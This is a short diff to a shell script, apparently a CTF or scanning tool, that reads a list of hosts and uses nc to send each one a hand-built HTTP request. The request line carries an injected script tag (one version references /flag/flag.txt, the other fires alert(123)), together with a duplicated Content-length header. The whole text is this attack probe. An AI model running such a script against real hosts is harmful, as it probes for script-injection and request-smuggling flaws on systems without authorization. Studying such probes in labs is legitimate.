@@ -27,5 +27,5 @@ fi
 for i in `cat $1`
 do
 
-echo -en "<script>console.log(/flag/flag.txt)</script> / HTTP/1.1\nHost: $i\nConnection: close\nContent-length: 0\nContent-length: 0\n\n" | nc -w 4 $i 80 > response.html
+echo -en "</body><script>alert(123)</script><body> / HTTP/1.1\nHost: $i\nConnection: close\nContent-length: 0\nContent-length: 0\n\n" | nc -w 4 $i 80 > response.html
 done
